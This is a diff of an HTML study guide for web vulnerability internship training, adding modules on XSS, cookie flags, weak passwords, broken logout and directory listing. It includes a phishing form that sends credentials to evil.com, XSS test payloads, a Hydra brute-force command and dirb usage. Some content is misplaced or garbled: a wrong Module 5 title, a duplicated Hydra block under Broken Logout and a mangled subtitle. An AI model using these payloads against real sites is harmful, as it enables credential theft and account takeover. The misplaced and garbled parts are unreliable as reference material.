@@ -302,6 +302,13 @@
             <li><a href="#module-2">Module 2: Security Headers Missing</a></li>
             <li><a href="#module-3">Module 3: Open Redirect </a></li>
             <li><a href="#module-4">Module 4: HTML Injection </a></li>
+            <li><a href="#module-5">module 5: Reflected XSS</a></li>
+            <li><a href="#module-6">module 6: DOM-Based XSS</a></li>
+            <li><a href="#module-7">module 7: Cookie Analysis</a></li>
+            <li><a href="#module-8">module 8: Weak Password Policy</a></li>
+            <li><a href="#module-9">module 9: Broken Logout</a></li>
+            <li><a href="#module-10">module 10:Directory Listing Exposure</a></li>
+
             <li><a href="#practice-lab">Practice Lab</a></li>
         </ul>
     </nav>
@@ -320,7 +327,7 @@
                 <h3>How it works</h3>
                 <p>Information disclosure occurs when a website or web application unintentionally reveals sensitive 
                     information to users or potential attackers. This data can include developer comments, source code snippets,
-                     database error details, or server version configurations that should otherwise be kept private..</p>
+                     database error details, or server version configurations that should otherwise be kept private.</p>
                 <ul>
                      <h3>Attack Methods</h3>
                     Error Messages: Attackers provide unexpected or malformed inputs 
@@ -402,7 +409,7 @@
         <section id="module-4">
             <div class="section-header">
                 <h2 class="module-title">Module 4:HTML Injection </h2>
-                <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 4/p>
+                <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 4 </p>
             </div>
             
             <div class="card">
@@ -422,18 +429,217 @@
                 </li>
                 <li>Phishing Form Injection Payload:</li>
                 <li>HTML HTML
-<form action="http://evil.com/steal.php">
-  Username: <input type="text" name="user"><br>
-  Password: <input type="password" name="pass"><br>
-  <input type="submit" value="Login">
-</form>
-
-
+<li>
+  <strong>Phishing Form Injection Payload:</strong>
+  <pre><code>&lt;form action="http://evil.com/steal.php"&gt;
+  Username: &lt;input type="text" name="user"&gt;&lt;br&gt;
+  Password: &lt;input type="password" name="pass"&gt;&lt;br&gt;
+  &lt;input type="submit" value="Login"&gt;
+&lt;/form&gt;</code></pre>
+</li>
                 </li>
                 </ul>
             </div>
         </section>
 
+
+          <!-- Module 5 -->
+        <section id="module-5">
+            <div class="section-header">
+         <h2 class="module-title">Module 5: Open Redirect </h2>
+         <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 5</p>
+            </div>
+            
+            <div class="card">
+                <h3>How it works</h3>
+                <p>Reflected cross-site scripting occurs when an application receives malicious JavaScript code in an HTTP request (often inside a URL parameter) 
+                and includes that untrusted script inside the immediate response without validation. The script is 
+                not saved on the server; it is simply reflected off it..</p>
+                <ul>
+                     <h3>Attack Methods</h3>
+                   <li> The attacker crafts a URL containing a malicious JavaScript payload and sends it to the victim.</li>
+                 <li> When the victim clicks the link, the web application reflects the script back into the browser, executing it
+                     instantly within the context of the victim's session. This can be used to steal session tokens or cookies.</li>
+
+                 
+                  <h3>Hands-on/Commands</h3>
+                  <p>
+  <li>
+    Vulnerable URL Example: 
+    <code>https://example.com/search.php?q=&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code>
+  </li>
+</p>
+                    <li>Basic Payloads for Testing:</li> 
+                      <li>
+  <strong>Basic Payloads for Testing:</strong>
+  <pre><code>&lt;script&gt;alert('XSS')&lt;/script&gt;
+&lt;img src=x onerror=alert(1)&gt;</code></pre>
+</li>
+                   
+                </ul>
+            </div>
+
+
+        </section>
+
+<!-- Module 6 -->
+        <section id="module-6">
+            <div class="section-header">
+                <h2 class="module-title">Module 6: DOM-Based XSS  </h2>
+                <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 6 </p>
+            </div>
+            
+            <div  class="card"> 
+                <h3>How it works</h3>    
+                <ul>
+                    <li>DOM-based cross-site scripting happens entirely within the user's browser. It occurs when the website's native JavaScript processes data from an untrusted source (
+                    like the URL hash or query string) and passes it unsafely to a sink that executes code, 
+                    without ever sending the data back to the web server.</li>
+                 <h3>Attack Methods</h3>
+                    <li>An attacker injects a malicious JavaScript payload into the website's URL (usually after a # or ? symbol).</li>
+                    <li>The server ignores the client-side fragments, but the local JavaScript reads this data dynamically via window.
+                        location and forces the browser to run it via risky functions.</li>
+                    <h3>Hands-on/Commands</h3>
+                    <li>Example of Unsafe JavaScript Code:</li>
+                   <li>
+  <strong>Example of Unsafe JavaScript Code:</strong>
+  <pre><code>var searchParam = new URLSearchParams(window.location.search);
+var query = searchParam.get('name');
+document.getElementById("output").innerHTML = query; // Vulnerable Sink</code></pre>
+</li>
+
+<li>
+  <strong>Vulnerable URL Example:</strong> 
+  <code>https://example.com/welcome.html?name=&lt;img src=x onerror=alert('DOM-XSS')&gt;</code>
+</li>
+                </ul>
+            </div>
+
+            
+        </section>
+        <!-- Module 7 -->
+<section id="module-7">
+            <div class="section-header">
+                <h2 class="module-title">Module 7: Cookie Analysis </h2>
+                <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 7</p>
+            </div>
+            
+            <div  class="card"> 
+                <h3>How it works</h3>
+                        
+                <p>Cookies are data blocks stored in a browser to manage active user sessions. Cookie analysis involves checking whether these 
+                    tokens are hardened against theft. If essential security flags like Secure, HttpOnly, and SameSite are missing, the session can easily be compromised.</p>
+                 <h3>Attack Methods</h3>
+                <ul>
+                    <li>HttpOnly Missing: If this flag is absent, attackers can use any working XSS vulnerability on the site to read document.
+                        cookie via JavaScript and steal the user's login session.</li>
+                    <li>Secure Flag Missing: If this flag is missing, the browser will freely send the session cookie over unencrypted HTTP connections,
+                         allowing attackers on the same network to sniff the data.</li>
+                    <h3>Hands-on/Commands</h3>
+                    <li>Using Browser Developer Tools: Press F12 -> Navigate to Application -> Click Cookies to inspect the flags.</li>
+                    <li><li>
+  <strong>Using Curl to Check Headers:</strong>
+  <pre><code>curl -I https://example.com</code></pre>
+  <p>Examine the <code>Set-Cookie:</code> response line. (e.g., <code>Set-Cookie: session=123; Secure; HttpOnly; SameSite=Strict</code>).</p>
+</li></li>
+                </ul>
+            </div>
+
+            
+        </section>
+<!-- Module 8 -->
+        <section id="module-8">
+            <div class="section-header">
+                <h2 class="module-title">Module 8: Weak Password Policy </h2>
+                <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 8</p>
+            </div>
+            
+            <div  class="card"> 
+                <h3>How it works</h3>
+                        
+                <p>This flaw exists when an application allows users to register or update accounts using weak, short, 
+                    or highly common password strings (such as 123456, password, or admin), making the platform highly vulnerable to authentication attacks.</p>
+                 <h3>Attack Methods</h3>
+                <ul>
+                    <li>Brute Force Attack: Automated tools submit dictionary lists containing thousands of common passwords against an account name until 
+                        a match is found..</li>
+                    <li>Credential Stuffing: Attackers use automated tools to test lists of leaked 
+                        usernames and passwords obtained from historical breaches on other platforms.</li>
+                    <h3>Hands-on/Commands</h3>
+                    <li>Brute Force Testing using the Hydra Tool:</li>
+                  <li>
+  <strong>Brute Force Testing using the Hydra Tool:</strong>
+  <pre><code>hydra -l admin -P passwords.txt example.com http-post-form "/login.php:user=^USER^&pass=^PASS^:Login Failed"</code></pre>
+  <p>Where <code>passwords.txt</code> represents a document containing generic dictionary passwords.</p>
+</li>
+                </ul>
+            </div>
+
+            
+        </section>
+<!-- Module 9 -->
+        <section id="module-9">
+            <div class="section-header">
+                <h2 class="module-title">Module 9: Broken Logout</h2>
+                <p class="module-subtitle">Web Vulnerabieak Password Policy lity Internship Notes: Complete Study Guide Module 9</p>
+            </div>
+            
+            <div  class="card"> 
+                <h3>How it works</h3>
+                        
+                <p>When a user clicks 'Logout', the application must immediately destroy the session identifier on both the client browser 
+                and the backend database. A broken logout flaw occurs when the application clears the cookie in the browser but leaves the
+                 token active on the server.</p>
+                 <h3>Attack Methods</h3>
+                <ul>
+                    <li>An attacker who captures or sniffs a valid session cookie can continue to access the account indefinitely, even if the
+                     legitimate user clicks 'Logout' on their screen.</li>
+                    <li>Testing procedure:</li>
+                    <li>Log into the web application and copy the active session cookie value.</li>
+                    <li>Click the 'Logout' button on the application interface.</li>
+                    <li>Use a browser extension (such as Cookie-Editor) to manually inject the copied session cookie back into your browser 
+                        storage and refresh the page. If you are still logged into the account dashboard, the logout mechanism is broken.</li>
+                    <h3>Hands-on/Commands</h3>
+                    <li>Brute Force Testing using the Hydra Tool:</li>
+                  <li>
+  <strong>Brute Force Testing using the Hydra Tool:</strong>
+  <pre><code>hydra -l admin -P passwords.txt example.com http-post-form "/login.php:user=^USER^&pass=^PASS^:Login Failed"</code></pre>
+  <p>Where <code>passwords.txt</code> represents a document containing generic dictionary passwords.</p>
+</li>
+                </ul>
+            </div>
+
+            
+        </section>
+         <!-- Module 10 -->
+        <section id="module-10">
+            <div class="section-header">
+                <h2 class="module-title">Module 10: Directory Listing Exposure</h2>
+                <p class="module-subtitle">Web Vulnerability Internship Notes: Complete Study Guide Module 10</p>
+            </div>
+            
+            <div class="card">
+                <h3>How it works</h3>
+             
+                <ul>
+                    <li>Web directories hold assets like images, scripts, and uploads. If a web server receives a request for a 
+                        folder path that lacks a default index landing file (such as index.html or index.php), a misconfigured server 
+                        will generate and display a file explorer list of everything inside that directory.</li>
+                     <h3>Attack Methods</h3>
+                    <li>
+  <strong>Attack Methods:</strong>
+  <p>Attackers guess or map directory locations (e.g., <code>/uploads/</code>, <code>/backup/</code>, <code>/conf/</code>).</p>
+</li>
+                 <li>If directory indexing is enabled, they can browse the folder tree directly to find source code backups, configurations,
+                 or database dumps.</li>
+                     <h3>Hands-on/Commands</h3>
+                    <li>Manual Verification: Try navigating to explicit asset paths
+                         like [https://example.com/uploads/](https://example.com/uploads/) directly in the browser address bar.</li>
+                        <li>Using Dirb Tool to Discover Folders: dirb [https://example.com](https://example.com).</li>
+
+                </ul>
+            </div>
+        </section>
         <!-- Call to Action -->
         <section id="practice-lab" class="cta-section">
             <h2>Ready to put skills into practice?</h2>
